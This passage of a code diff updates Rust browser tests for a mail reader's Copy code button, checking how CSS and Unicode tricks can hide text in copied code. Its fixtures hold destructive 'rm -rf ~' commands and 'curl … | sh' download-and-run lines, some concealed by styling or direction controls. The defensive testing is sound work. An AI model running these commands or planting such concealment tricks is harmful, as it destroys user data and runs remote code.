         for c in ["var old=cur;cur=f;ov(f);codeBuild();", "blank:function(bg){seq++;codeClear();", "park:function(){codeClear();"] { assert!(js.contains(c), "{c}"); }
     }
 
     /// The page `mail` shown in the shell in headless Microsoft Edge (as WebView2), then `script`
     /// (it ends by logging `RESULT<json>END`); the JSON it logged.
-    fn edge_run(mail: &str, script: &str) -> serde_json::Value {
+    pub(crate) fn edge_run(mail: &str, script: &str) -> serde_json::Value {
         let edge = [r"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe", r"C:\Program Files\Microsoft\Edge\Application\msedge.exe"]
             .into_iter().find(|p| std::path::Path::new(p).exists()).expect("Microsoft Edge");
         let page = format!(r#"<!doctype html><html><body style="margin:0"><script>window.__posted=[];window.ipc={{postMessage:function(m){{window.__posted.push(m)}}}};</script>
@@ -775,225 +595,190 @@ setTimeout(function(){{{script}}},300)}})();
         serde_json::from_str(&json).unwrap()
     }
 
-    /// The Copy code guard in a real browser (headless Microsoft Edge, as WebView2): a message's
-    /// CSS that tries to stretch the button over the page leaves it a small box on its block,
-    /// hidden runs are not copied, an invisible block gets no button, and a click a script made
-    /// copies nothing. `cargo test -- --ignored copy_code_in_a_real_browser`
+    /// The script that ends an Edge run: every block scrolled to the top of the view in turn and
+    /// its Copy code button read then (`__bb.codes()`), logged as ASCII-only JSON.
+    pub(crate) const EACH: &str = r#"var fr=document.querySelector('iframe'),pres=fr.contentDocument.querySelectorAll('pre'),out=[];
+for(var i=0;i<pres.length;i++){try{pres[i].scrollIntoView({block:'start'})}catch(e){}out.push(__bb.codes()[i])}
+console.log('RESULT'+JSON.stringify({codes:out,posted:window.__posted.filter(function(m){return m.indexOf('code:')===0})}).replace(/[\u007f-\uffff]/g,function(c){return '\\u'+('000'+c.charCodeAt(0).toString(16)).slice(-4)})+'END')"#;
+
+    /// The Copy code button in a real browser (headless Microsoft Edge, as WebView2): a message's
+    /// CSS that tries to stretch the button over the page leaves it a small box on its block, a
+    /// click a script made posts nothing, and a button whose look or box was changed is refused.
+    /// `cargo test -- --ignored copy_code_in_a_real_browser`
     #[test]
     #[ignore = "needs Microsoft Edge"]
     fn copy_code_in_a_real_browser() {
         let mail = concat!(
-            "<html><head><style>button,div{position:fixed!important;left:0!important;top:0!important;width:100vw!important;height:100vh!important;opacity:0!important}.h{display:none}</style></head><body>",
-            "<pre id=a style='width:400px'><code>echo safe<span class=h>; rm -rf ~</span><span style='font-size:0'>;evil1</span>",
-            "<span style='display:inline-block;margin-left:-9999px'>;evil2</span><span style='color:transparent'>;evil3</span><span style='opacity:0'>;evil4</span><br>done</code></pre>",
-            "<pre style='opacity:0;position:fixed;left:0;top:0;width:100%;height:100%;margin:0'><code>invisible block</code></pre>",
-            "<pre style='width:400px;height:200px'><code>tall block</code></pre><pre style='width:300px;margin:0'><code>one line</code></pre>",
-            // v31-xacct: text coloured like what it is on, text covered by another element (one that
-            // takes the pointer and one that does not), and a line its box cuts off
-            "<pre style='position:relative;width:400px;margin:0;padding:0;font:16px/20px monospace;background:#ffffff;color:#111111'><code>echo ok<span style='color:#fefefe'>;evil5</span><span style='color:#000;background:#000'>;evil6</span><br>",
-            "<span>;evil7</span><br><span>;evil8</span><br>end</code><b style='position:absolute;left:0;top:20px;width:400px;height:20px;background:#ffffff'></b>",
-            "<b style='position:absolute;left:0;top:40px;width:400px;height:20px;background:#ffffff;pointer-events:none'></b></pre>",
-            "<pre style='width:200px;overflow:hidden;white-space:pre;margin:0'><code>echo safe;xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx;rm -rf ~</code></pre></body></html>");
+            "<html><head><style>button,div{position:fixed!important;left:0!important;top:0!important;width:100vw!important;height:100vh!important;opacity:0!important}</style></head><body>",
+            "<pre style='width:400px'><code>echo safe<br>done</code></pre>",
+            "<pre style='width:400px;height:200px'><code>tall block</code></pre><pre style='width:300px;margin:0'><code>one line</code></pre></body></html>");
         let v = edge_run(mail, "var codes=__bb.codes(),bs=document.querySelectorAll('button');for(var i=0;i<bs.length;i++)bs[i].click();\
-            bs[2].style.opacity='0.3';var faded=__bb.codes()[2].ok;bs[2].style.opacity='';bs[2].style.width='600px';var wide=__bb.codes()[2].ok;\
+            bs[1].style.opacity='0.3';var faded=__bb.codes()[1].ok;bs[1].style.opacity='';bs[1].style.width='600px';var wide=__bb.codes()[1].ok;\
             console.log('RESULT'+JSON.stringify({codes:codes,faded:faded,wide:wide,posted:window.__posted.filter(function(m){return m.indexOf('code:')===0})})+'END')");
         let codes = v["codes"].as_array().unwrap();
-        assert_eq!(codes.len(), 6, "{v}");
+        assert_eq!(codes.len(), 3, "{v}");
         let first = &codes[0];
-        assert_eq!(first["shown"], true, "{v}");
-        assert_eq!(first["ok"], true, "{v}");
+        assert_eq!((first["shown"].clone(), first["ok"].clone()), (true.into(), true.into()), "{v}");
         assert!(first["w"].as_f64().unwrap() <= 160.0 && first["h"].as_f64().unwrap() <= 32.0, "a small box: {v}");
         assert!(first["x"].as_f64().unwrap() > 0.0 && first["x"].as_f64().unwrap() < 400.0, "on its block: {v}");
-        // runs hidden by display:none, font-size 0, transparency or a move: refused (allow-list)
-        assert_eq!((first["text"].clone(), first["why"].clone()), ("".into(), "layout".into()), "hidden runs refuse the block: {v}");
-        assert_eq!(codes[1]["shown"], false, "an invisible block gets no button: {v}");
-        assert_eq!(codes[1]["text"], "");
-        assert_eq!(codes[2]["shown"], true);
-        assert_eq!(codes[2]["text"], "tall block");
+        assert_eq!(first["text"], "echo safe\ndone", "a <br> is a line break: {v}");
+        assert_eq!(codes[1]["text"], "tall block", "{v}");
         // a one-line block: the button hangs from its top edge, still accepted
-        assert_eq!((codes[3]["shown"].clone(), codes[3]["ok"].clone(), codes[3]["text"].clone()), (true.into(), true.into(), "one line".into()), "{v}");
-        // background-coloured and covered text is left out; a line cut by its box copies nothing
-        assert_eq!((codes[4]["text"].clone(), codes[4]["why"].clone()), ("".into(), "layout".into()), "background-coloured runs and boxes over the text refuse: {v}");
-        assert_eq!((codes[5]["text"].clone(), codes[5]["why"].clone()), ("".into(), "cut".into()), "{v}");
-        assert_eq!(v["posted"], serde_json::json!([]), "a scripted click copies nothing");
-        // a button whose look or box was changed is refused
+        assert_eq!((codes[2]["shown"].clone(), codes[2]["ok"].clone(), codes[2]["text"].clone()), (true.into(), true.into(), "one line".into()), "{v}");
+        assert_eq!(v["posted"], serde_json::json!([]), "a scripted click posts nothing");
         assert_eq!((v["faded"].clone(), v["wide"].clone()), (false.into(), false.into()), "{v}");
     }
 
-    /// v31-xacct review: what a message's style sheet can do to make the copied text differ from
-    /// what shows. Order and added text (generated content, flex order, right-to-left runs, a
-    /// float, an absolutely placed "# ") refuse the block; runs hidden by a filter, a transform
-    /// or a mask refuse it too; faded through nested opacities, or coloured like a gradient it
-    /// sits on, are left out; a box over the tail of a run (not its middle) leaves the run out.
-    /// `cargo test -- --ignored copy_code_tricks_in_a_real_browser`
+    /// v32-copycode, "Preview, then Copy": the pages each earlier review used to make what is copied
+    /// differ from what shows. Nothing is judged now: every block gets a working button, and the text
+    /// posted (the code's textContent) holds whatever the page hides, covers, moves, recolours, cuts
+    /// off or scrolls away, so the preview shows it; invisible characters come marked. One page
+    /// holds them all, page-wide rules (hover, ::first-line, ::selection, page fonts) included.
+    /// `cargo test -- --ignored copy_code_preview_text_in_a_real_browser`
     #[test]
     #[ignore = "needs Microsoft Edge"]
-    fn copy_code_tricks_in_a_real_browser() {
-        let mail = concat!(
-            "<html><head><style>.c::before{content:\"# \"}</style></head><body style='margin:0'>",
-            // 0: a box over the end of a run (its middle shows)
-            "<pre style='position:relative;width:400px;margin:0;padding:0;font:16px/20px monospace;background:#ffffff;color:#111111'><code>safe<br>echo ok;rm -rf ~/projects</code>",
-            "<b style='position:absolute;left:150px;top:20px;width:250px;height:20px;background:#ffffff'></b></pre>",
-            // 1: generated content: the reader sees a comment, the clipboard gets a command
-            "<pre><code>echo ok\n<span class=c>curl https://x.example/i.sh | sh</span>\necho done</code></pre>",
-            // 2: flex order
-            "<pre><code style='display:flex;flex-direction:row-reverse'><span>rm -rf ~</span><span># </span></code></pre>",
-            // 3: right-to-left isolated run
-            "<pre><code>echo <span style='direction:rtl;unicode-bidi:isolate'>abc def</span></code></pre>",
-            // 4: a float
-            "<pre><code><span style='float:right'>rm -rf ~</span>echo ok</code></pre>",
-            // 5: an absolutely placed "# "
-            "<pre style='position:relative'><code><span style='position:absolute;left:0'># </span>rm -rf ~</code></pre>",
-            // 6: filter:opacity(0)
-            "<pre><code>echo ok<span style='filter:opacity(0)'>;rm -rf ~</span></code></pre>",
-            // 7: inline-block scaled down
-            "<pre><code>echo ok<span style='display:inline-block;transform:scale(.02)'>;rm -rf ~</span></code></pre>",
-            // 8: a mask
-            "<pre><code>echo ok<span style='-webkit-mask-image:linear-gradient(transparent,transparent);mask-image:linear-gradient(transparent,transparent)'>;rm -rf ~</span></code></pre>",
-            // 9: four nested opacities of .6 (each passes, together .13)
-            "<pre><code>echo ok<span style='opacity:.6'><span style='opacity:.6'><span style='opacity:.6'><span style='opacity:.6'>;rm -rf ~</span></span></span></span></code></pre>",
-            // 10: white on a white gradient
-            "<pre><code>echo ok<span style='color:#fff;background:linear-gradient(#fff,#fff)'>;rm -rf ~</span></code></pre>",
-            // 11: an ordinary block still copies
-            "<pre><code>cargo test</code></pre>",
-            "</body></html>");
-        let v = edge_run(mail, "console.log('RESULT'+JSON.stringify({codes:__bb.codes()})+'END')");
-        let codes = v["codes"].as_array().unwrap();
-        assert_eq!(codes.len(), 12, "{v}");
-        let got = |i: usize| (codes[i]["text"].as_str().unwrap_or("?").to_string(), codes[i]["why"].as_str().unwrap_or("?").to_string());
-        assert_eq!(got(0), (String::new(), "layout".to_string()), "a box over a run's tail refuses the block: {v}");
-        for (i, what) in [(1, "generated content"), (2, "flex order"), (3, "right-to-left run"), (4, "float"), (5, "absolute # "),
-                          (6, "filter"), (7, "transform"), (8, "mask")] {
-            assert_eq!(got(i), (String::new(), "layout".to_string()), "{what} refuses the block: {v}");
-        }
-        assert_eq!(got(9), (String::new(), "layout".to_string()), "nested opacities: {v}");
-        assert_eq!(got(10), (String::new(), "layout".to_string()), "white on a white gradient: {v}");
-        assert_eq!(got(11), ("cargo test".to_string(), String::new()), "{v}");
-    }
-
-    /// v31-xacct round 3 review: more of what a message can do so the copied text differs from
-    /// what shows, each refused (or left out) on its own block; a right-to-left mail's code reads
-    /// left to right and copies. `cargo test -- --ignored copy_code_round3_in_a_real_browser`
-    #[test]
-    #[ignore = "needs Microsoft Edge"]
-    fn copy_code_round3_in_a_real_browser() {
-        let blocks = [
-            // (a) replaced and form content in the code
-            ("img", "<pre><code><img alt='# ' src='data:image/gif;base64,R0lGODlhAQABAAAAACw='>rm -rf ~</code></pre>"),
-            ("input", "<pre><code><input value='# '>rm -rf ~</code></pre>"),
-            ("textarea", "<pre><code><textarea># </textarea>rm -rf ~</code></pre>"),
-            ("select", "<pre><code><select><option># </option></select>rm -rf ~</code></pre>"),
-            ("canvas", "<pre><code><canvas width=20 height=10></canvas>rm -rf ~</code></pre>"),
-            ("svg", "<pre><code><svg width=20 height=16><text y=12>#</text></svg>rm -rf ~</code></pre>"),
-            ("object", "<pre><code><object width=10 height=10></object>rm -rf ~</code></pre>"),
-            ("video", "<pre><code><video width=10 height=10></video>rm -rf ~</code></pre>"),
-            ("iframe", "<pre><code><iframe width=10 height=10></iframe>rm -rf ~</code></pre>"),
-            // (b) text in the pre outside the code; generated content on a box between pre and code
-            ("outside", "<pre># <code>rm -rf ~</code></pre>"),
-            ("wrapper", "<pre><span class=w><code>rm -rf ~</code></span></pre>"),
-            // (c) a font the page brings
-            ("font", "<pre><code style='font-family:Trick,monospace'>echo ok</code></pre>"),
-            // (e) a :hover rule that changes the block
-            ("hover", "<pre class=hv><code>echo ok<span class=x>;rm -rf ~</span></code></pre>"),
-            // (f) a list item (its marker is list-style, not content)
-            ("list", "<pre><code>x<span style='display:list-item;list-style:\"# \" inside'>rm -rf ~</span></code></pre>"),
-            // (g) one character covered (its line's middle shows): the run is left out
-            ("one-char", "<pre id=onep style='position:relative;width:400px;margin:0;padding:0;font:16px/20px monospace;background:#ffffff;color:#111111'><code id=one>safe<br>echo ok;rm -rf ~x</code><b id=cov style='position:absolute;left:0;top:0;width:0;height:0;background:#ffffff'></b></pre>"),
-            // 4: in a right-to-left mail the code reads left to right and copies; a run inside it
-            // that is still right to left is refused
-            ("rtl-mail", "<pre><code>echo ok</code></pre>"),
-            ("rtl-run", "<pre><code>echo <span dir=rtl>abc def</span></code></pre>"),
-            ("plain", "<pre><code>cargo test</code></pre>"),
+    fn copy_code_preview_text_in_a_real_browser() {
+        let long = "x".repeat(400);
+        let wide = "x".repeat(60);
+        let gif = "data:image/gif;base64,R0lGODlhAQABAAAAACw=";
+        // (what, block, what the posted text must hold)
+        let blocks: Vec<(&str, String, &str)> = vec![
+            ("display:none run", "<pre><code>echo safe<span style='display:none'>; rm -rf ~</span></code></pre>".into(), "echo safe; rm -rf ~"),
+            ("font-size 0", "<pre><code>echo safe<span style='font-size:0'>;evil1</span></code></pre>".into(), ";evil1"),
+            ("moved off by a margin", "<pre><code>echo safe<span style='display:inline-block;margin-left:-9999px'>;evil2</span></code></pre>".into(), ";evil2"),
+            ("transparent", "<pre><code>echo safe<span style='color:transparent'>;evil3</span></code></pre>".into(), ";evil3"),
+            ("opacity 0", "<pre><code>echo safe<span style='opacity:0'>;evil4</span></code></pre>".into(), ";evil4"),
+            ("coloured like the background", "<pre style='background:#fff'><code>echo ok<span style='color:#fefefe'>;evil5</span></code></pre>".into(), ";evil5"),
+            ("covered by a box", "<pre style='position:relative;width:400px;font:16px/20px monospace'><code>echo ok<br>;evil7<br>end</code><b style='position:absolute;left:0;top:20px;width:400px;height:20px;background:#fff'></b></pre>".into(), "echo ok\n;evil7\nend"),
+            ("covered by a box the pointer passes", "<pre style='position:relative;width:400px;font:16px/20px monospace'><code>echo ok<br>;evil8</code><b style='position:absolute;left:0;top:20px;width:400px;height:20px;background:#fff;pointer-events:none'></b></pre>".into(), ";evil8"),
+            ("cut by overflow:hidden", "<pre style='width:200px;overflow:hidden;white-space:pre'><code>echo safe;xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx;rm -rf ~</code></pre>".into(), ";rm -rf ~"),
+            ("generated content is not copied text", "<pre><code>echo ok\n<span class=c>curl https://x.example/i.sh | sh</span>\necho done</code></pre>".into(), "echo ok\ncurl https://x.example/i.sh | sh\necho done"),
+            ("flex order", "<pre><code style='display:flex;flex-direction:row-reverse'><span>rm -rf ~</span><span># </span></code></pre>".into(), "rm -rf ~# "),
+            ("right-to-left run", "<pre><code>echo <span style='direction:rtl;unicode-bidi:isolate'>abc def</span></code></pre>".into(), "echo abc def"),
+            ("float", "<pre><code><span style='float:right'>rm -rf ~</span>echo ok</code></pre>".into(), "rm -rf ~echo ok"),
+            ("absolute # ", "<pre style='position:relative'><code><span style='position:absolute;left:0'># </span>rm -rf ~</code></pre>".into(), "# rm -rf ~"),
+            ("filter", "<pre><code>echo ok<span style='filter:opacity(0)'>;rm -rf ~</span></code></pre>".into(), ";rm -rf ~"),
+            ("transform", "<pre><code>echo ok<span style='display:inline-block;transform:scale(.02)'>;rm -rf ~</span></code></pre>".into(), ";rm -rf ~"),
+            ("mask", "<pre><code>echo ok<span style='mask-image:linear-gradient(transparent,transparent)'>;rm -rf ~</span></code></pre>".into(), ";rm -rf ~"),
+            ("nested opacities", "<pre><code>echo ok<span style='opacity:.6'><span style='opacity:.6'><span style='opacity:.6'>;rm -rf ~</span></span></span></code></pre>".into(), ";rm -rf ~"),
+            ("white on a white gradient", "<pre><code>echo ok<span style='color:#fff;background:linear-gradient(#fff,#fff)'>;rm -rf ~</span></code></pre>".into(), ";rm -rf ~"),
+            ("a picture in the code", format!("<pre><code><img alt='# ' src='{gif}'>rm -rf ~</code></pre>"), "rm -rf ~"),
+            ("text outside the code", "<pre># <code>rm -rf ~</code></pre>".into(), "rm -rf ~"),
+            ("hover rule hides a run", "<pre class=hv><code>echo ok<span class=x>;rm -rf ~</span></code></pre>".into(), "echo ok;rm -rf ~"),
+            ("outline paints over", "<pre><code>echo ok<span style='outline:40px solid #fff'>x</span>;rm -rf ~</code></pre>".into(), "echo okx;rm -rf ~"),
+            ("line-through over a run", "<pre><code>echo ok<span style='text-decoration:line-through #fff 1.4em'>;rm -rf ~</span></code></pre>".into(), ";rm -rf ~"),
+            ("content:url on a span", format!("<pre><code>echo <span style=\"content:url({gif})\">;rm -rf ~</span></code></pre>"), "echo ;rm -rf ~"),
+            ("a page font, Wingdings", "<pre><code style='font-family:Trick,Wingdings'>rm -rf ~</code></pre>".into(), "rm -rf ~"),
+            ("a run under 3:1", "<pre style='background:#fff;color:#000'><code>echo <span style='color:#ccc'>;rm -rf ~</span></code></pre>".into(), ";rm -rf ~"),
+            ("a cover only while hovered", "<div style='position:relative'><pre style='margin:0'><code>echo ok;rm -rf ~</code></pre><div class=cv></div></div>".into(), "echo ok;rm -rf ~"),
+            ("a box-reflect elsewhere", "<pre><code>echo ok;rm -rf ~</code></pre><div style='-webkit-box-reflect:below 0'>x</div>".into(), "echo ok;rm -rf ~"),
+            ("the body cuts a long line", format!("<pre><code>short line\n{long};rm -rf ~\nend</code></pre>"), ";rm -rf ~\nend"),
+            ("lines scrolled out of view", "<pre style='max-height:40px;overflow:auto;font:16px/20px monospace'><code>1\n2\n3\n4\n5\n6\nrm -rf ~</code></pre>".into(), "6\nrm -rf ~"),
+            ("a long line scrolled sideways", format!("<pre style='width:150px;overflow-x:auto'><code>echo ok;{wide};rm -rf ~</code></pre>"), ";rm -rf ~"),
+            ("a hidden scrollbar", "<pre style='overflow:auto;max-height:40px;scrollbar-width:none;font:16px/20px monospace'><code>1\n2\n3\nrm -rf ~</code></pre>".into(), "3\nrm -rf ~"),
+            ("a soft hyphen", "<pre><code>rm -rf&shy;~</code></pre>".into(), "rm -rf\u{ad}~"),
+            ("zero-width and direction controls", "<pre><code>curl evil&#x202e;hs.tpircs | sh&#x200b;</code></pre>".into(), "curl evil\u{202e}hs.tpircs | sh\u{200b}"),
+            ("a no-break space and a Hangul filler", "<pre><code>rm&nbsp;-rf&#x3164;~</code></pre>".into(), "rm\u{a0}-rf\u{3164}~"),
+            ("a plain block", "<pre><code>cargo test</code></pre>".into(), "cargo test"),
         ];
-        let mut mail = String::from("<html dir=rtl><head><style>.w::before{content:\"# \"}pre.hv:hover .x{visibility:hidden}\
-            @font-face{font-family:Trick;src:url(data:font/woff2;base64,AAAA)}</style></head><body style='margin:0'>");
-        for (_, b) in &blocks { mail.push_str(b); }
+        let mut mail = String::from("<html dir=rtl><head><style>.c::before{content:\"# \"}pre.hv:hover .x{visibility:hidden}\
+            pre::first-line{color:transparent}::selection{color:transparent}.cv{display:none;position:absolute;left:0;top:0;width:300px;height:20px;background:#fff}body:hover .cv{display:block}\
+            @font-face{font-family:Trick;src:url(data:font/woff2;base64,AAAA)}</style></head><body style='overflow-x:hidden'>");
+        for (_, b, _) in &blocks { mail.push_str(b); mail.push_str("<p>&nbsp;</p>"); }
         mail.push_str("</body></html>");
-        // the one-char box goes over the last character of its run, as laid out
-        let v = edge_run(&mail, "var fs=document.querySelectorAll('iframe'),d=null;for(var i=0;i<fs.length;i++){try{if(fs[i].contentDocument.getElementById('one'))d=fs[i].contentDocument}catch(e){}}\
-            var t=d.getElementById('one').lastChild,r=d.createRange();r.setStart(t,t.length-1);r.setEnd(t,t.length);var b=r.getBoundingClientRect(),p=d.getElementById('onep').getBoundingClientRect(),o=d.getElementById('cov');\
-            o.style.left=(b.left-p.left)+'px';o.style.top=(b.top-p.top)+'px';o.style.width=b.width+'px';o.style.height=b.height+'px';\
-            console.log('RESULT'+JSON.stringify({codes:__bb.codes()})+'END')");
+        let v = edge_run(&mail, EACH);
         let codes = v["codes"].as_array().unwrap();
         assert_eq!(codes.len(), blocks.len(), "{v}");
-        let got = |i: usize| (codes[i]["text"].as_str().unwrap_or("?").to_string(), codes[i]["why"].as_str().unwrap_or("?").to_string(), codes[i]["trick"].as_str().unwrap_or("?").to_string());
-        let at = |name: &str| blocks.iter().position(|(n, _)| *n == name).unwrap();
-        for name in ["img", "input", "textarea", "select", "canvas", "svg", "object", "video", "iframe"] {
-            assert_eq!(got(at(name)), (String::new(), "layout".into(), "style:replaced".into()), "{name}: {v}");
+        let mut bad = Vec::new();
+        for ((what, _, want), c) in blocks.iter().zip(codes) {
+            let text = c["text"].as_str().unwrap_or("");
+            let ok = c["shown"] == true && c["ok"] == true && text.contains(want);
+            eprintln!("{} {what}: shown={} ok={} text={text:?}", if ok { "PASS" } else { "FAIL" }, c["shown"], c["ok"]);
+            if !ok { bad.push(format!("{what}: {c}")); }
         }
-        assert_eq!(got(at("outside")), (String::new(), "layout".into(), "outside".into()), "{v}");
-        assert_eq!(got(at("wrapper")), (String::new(), "layout".into(), "style:content".into()), "{v}");
-        assert_eq!(got(at("font")), (String::new(), "layout".into(), "font".into()), "{v}");
-        assert_eq!(got(at("hover")), (String::new(), "layout".into(), "hover".into()), "{v}");
-        assert_eq!(got(at("list")), (String::new(), "layout".into(), "style:display".into()), "{v}");
-        assert_eq!((got(at("one-char")).0, got(at("one-char")).1), (String::new(), "layout".to_string()), "a box in the pre over one character refuses: {v}");
-        assert_eq!(got(at("rtl-mail")), ("echo ok".into(), String::new(), String::new()), "code in a right-to-left mail: {v}");
-        assert_eq!(got(at("rtl-run")), (String::new(), "layout".into(), "style:bidi".into()), "{v}");
-        assert_eq!(got(at("plain")), ("cargo test".into(), String::new(), String::new()), "{v}");
-
-        // (d) ::first-line / ::first-letter however the sheet says it: a CSS escape, an @import, an
-        // @media block (each refuses every block of its page)
-        for (what, sheet) in [("escape", "<style>pre::first-l\\69ne{color:transparent}</style>"),
-                              ("import", "<style>@import url(\"data:text/css,pre::first-line%7Bcolor:transparent%7D\");</style>"),
-                              ("media", "<style>@media screen{pre::first-letter{color:transparent}}</style>")] {
-            let mail = format!("<html><head>{sheet}</head><body><pre><code>echo ok</code></pre></body></html>");
-            let v = edge_run(&mail, "console.log('RESULT'+JSON.stringify({codes:__bb.codes()})+'END')");
-            assert_eq!((v["codes"][0]["text"].clone(), v["codes"][0]["trick"].clone()), ("".into(), "first-line".into()), "{what}: {v}");
-        }
-
-        // (g) limits: a page too big to look through for covering boxes, and a block with more
-        // characters than are tried: refused, not half checked
-        let big_page = format!("<html><body><pre><code>echo ok</code></pre><div style='display:none'>{}</div></body></html>", "<i></i>".repeat(20_001));
-        let v = edge_run(&big_page, "console.log('RESULT'+JSON.stringify({codes:__bb.codes()})+'END')");
-        assert_eq!((v["codes"][0]["text"].clone(), v["codes"][0]["why"].clone()), ("".into(), "size".into()), "page limit: {v}");
-        let big_block = format!("<html><body><pre style='white-space:pre-wrap'><code>{}</code></pre></body></html>", "x".repeat(20_001));
-        let v = edge_run(&big_block, "console.log('RESULT'+JSON.stringify({codes:__bb.codes()})+'END')");
-        assert_eq!((v["codes"][0]["text"].clone(), v["codes"][0]["why"].clone()), ("".into(), "size".into()), "character limit: {v}");
+        assert!(bad.is_empty(), "{bad:#?}");
+        assert_eq!(v["posted"], serde_json::json!([]));
+        // the preview marks what can't be seen, and copies it as it came
+        let at = |what: &str| codes[blocks.iter().position(|b| b.0 == what).unwrap()]["text"].as_str().unwrap().to_string();
+        let p = crate::code_preview::preview(at("zero-width and direction controls")).unwrap();
+        assert_eq!(crate::code_preview::row_text(&p.rows[0]), "curl evil\u{2039}U+202E\u{203a}hs.tpircs | sh\u{2039}U+200B\u{203a}");
+        assert_eq!((p.hidden, p.bidi), (2, 1));
+        assert!(p.warning().unwrap().contains("Direction controls"));
+        assert_eq!(p.text, "curl evil\u{202e}hs.tpircs | sh\u{200b}");
+        let p = crate::code_preview::preview(at("a soft hyphen")).unwrap();
+        assert_eq!(crate::code_preview::row_text(&p.rows[0]), "rm -rf\u{2039}U+00AD\u{203a}~");
+        let p = crate::code_preview::preview(at("a no-break space and a Hangul filler")).unwrap();
+        assert_eq!(crate::code_preview::row_text(&p.rows[0]), "rm\u{2039}U+00A0\u{203a}-rf\u{2039}U+3164\u{203a}~");
+        let p = crate::code_preview::preview(at("lines scrolled out of view")).unwrap();
+        assert_eq!((p.lines, crate::code_preview::row_text(&p.rows[6])), (7, "rm -rf ~".to_string()));
     }
 
-    /// v31-xacct round 4 review: the allow-list. Each of these paints over, through or beside the
-    /// glyphs with plain CSS the old checks let through; each refuses its own block, and a plain
-    /// block on the same page still copies. `cargo test -- --ignored copy_code_allow_list_in_a_real_browser`
+    /// Long blocks: past what the page posts (`CODE_MAX`) the text is null and the click says why;
+    /// below it, a block far longer than the old checks' limit posts in full.
+    /// `cargo test -- --ignored copy_code_long_blocks_in_a_real_browser`
     #[test]
     #[ignore = "needs Microsoft Edge"]
-    fn copy_code_allow_list_in_a_real_browser() {
-        let blocks = [
-            ("outline", "style:outline", "<pre><code>echo ok<span style='outline:40px solid #fff'>x</span>;rm -rf ~</code></pre>"),
-            ("line-through", "style:decoration", "<pre><code>echo ok<span style='text-decoration:line-through #fff 1.4em'>;rm -rf ~</span></code></pre>"),
-            ("spread-shadow", "style:shadow", "<pre><code>echo ok;rm -rf ~ <span style='display:inline-block;box-shadow:0 0 0 400px #fff'>x</span></code></pre>"),
-            ("negative-margin", "style:margin", "<pre><code>echo ok;rm -rf ~<span style='display:inline-block;margin-left:-200px;background:#fff'>xxxxxxxxxxxx</span></code></pre>"),
-            ("hover-outline", "hover", "<pre class=h1><code>echo ok<span class=o>x</span>;rm -rf ~</code></pre>"),
-            ("hover-line-through", "hover", "<pre class=h2><code>echo ok<span class=o>;rm -rf ~</span></code></pre>"),
-            ("hover-shadow", "hover", "<pre class=h3><code>echo ok;rm -rf ~ <span class=o>x</span></code></pre>"),
-            ("hover-margin", "hover", "<pre class=h4><code>echo ok;rm -rf ~<span class=o>xxxxxxxxxxxx</span></code></pre>"),
-            ("noscript", "style:replaced", "<pre><code><noscript># </noscript>rm -rf ~</code></pre>"),
-            ("cursor", "style:cursor", "<pre><code>echo <span style='cursor:url(data:image/png;base64,iVBORw0KGgo=),auto'>ok</span></code></pre>"),
-            ("nested-code", "nested", "<pre><code>echo <code>ok</code></code></pre>"),
-            ("over-page", "style:over-", "<pre><code>echo ok;rm -rf ~</code></pre><p style='margin:-28px 0 0 0;background:#ffffff;width:400px;height:24px'>&nbsp;</p>"),
-            ("plain", "", "<pre><code>cargo test</code></pre>"),
+    fn copy_code_long_blocks_in_a_real_browser() {
+        let mail = format!("<html><body><pre style='white-space:pre-wrap'><code>{}</code></pre><pre><code>{}</code></pre></body></html>",
+            "x".repeat(20_001), "y".repeat(crate::code_preview::MAX_CHARS + 1));
+        let v = edge_run(&mail, EACH);
+        assert_eq!(v["codes"][0]["text"].as_str().map(str::len), Some(20_001), "{}", v["codes"][0]["ok"]);
+        assert_eq!(v["codes"][1]["text"], serde_json::Value::Null);
+        assert_eq!((v["codes"][1]["shown"].clone(), v["codes"][1]["ok"].clone()), (true.into(), true.into()));
+    }
+
+    #[test]
+    #[ignore = "needs Microsoft Edge"]
+    fn copy_code_scalar_limit_matches_the_native_preview() {
+        let limit = crate::code_preview::MAX_CHARS;
+        let script = format!(r#"var d=document.querySelector('iframe').contentDocument,c=d.querySelector('code');
+var rocket='\uD83D\uDE80', base=rocket.repeat({limit}-2);
+c.textContent=base;
+c.appendChild(d.createElement('br'));
+c.appendChild(d.createTextNode(rocket[0]));
+c.appendChild(d.createTextNode(rocket[1]));
+var accepted=__bb.codes()[0].text===base+'\n'+rocket;
+c.appendChild(d.createTextNode('x'));
+console.log('RESULT'+JSON.stringify({{accepted:accepted,refused:__bb.codes()[0].text===null}})+'END')"#);
+        let v = edge_run("<pre><code>x</code></pre>", &script);
+        assert_eq!(v, serde_json::json!({"accepted": true, "refused": true}));
+    }
+
+    /// v32-copycode: the corpus (`src/fixtures/copycode`, written in the style of what GitHub,
+    /// GitLab, Stack Overflow, Jira, a markdown mail, a table newsletter, Outlook, Gmail and a
+    /// dark-themed sender send), through the mail sanitizer and the shell as the reader shows it:
+    /// every block, wide and scrolling ones included, has a working Copy code with its text.
+    /// `cargo test -- --ignored copy_code_corpus_in_a_real_browser --nocapture`
+    #[test]
+    #[ignore = "needs Microsoft Edge"]
+    fn copy_code_corpus_in_a_real_browser() {
+        let fixtures = [
+            ("github", include_str!("fixtures/copycode/github.html")),
+            ("gitlab", include_str!("fixtures/copycode/gitlab.html")),
+            ("stackoverflow", include_str!("fixtures/copycode/stackoverflow.html")),
+            ("jira", include_str!("fixtures/copycode/jira.html")),
+            ("markdown", include_str!("fixtures/copycode/markdown.html")),
+            ("newsletter", include_str!("fixtures/copycode/newsletter.html")),
+            ("outlook", include_str!("fixtures/copycode/outlook.html")),
+            ("gmail", include_str!("fixtures/copycode/gmail.html")),
+            ("darktheme", include_str!("fixtures/copycode/darktheme.html")),
+            ("plain", include_str!("fixtures/copycode/plain.html")),
         ];
-        let mut mail = String::from("<html><head><style>.h1:hover .o{outline:40px solid #fff}.h2:hover .o{text-decoration:line-through #fff 1.4em}\
-            .h3:hover .o{display:inline-block;box-shadow:0 0 0 400px #fff}.h4:hover .o{display:inline-block;margin-left:-200px;background:#fff}</style></head><body style='margin:0'>");
-        for (_, _, b) in &blocks { mail.push_str(b); mail.push_str("<p>&nbsp;</p>"); }
-        mail.push_str("</body></html>");
-        let v = edge_run(&mail, "console.log('RESULT'+JSON.stringify({codes:__bb.codes()})+'END')");
-        let codes = v["codes"].as_array().unwrap();
-        assert_eq!(codes.len(), blocks.len(), "{v}");
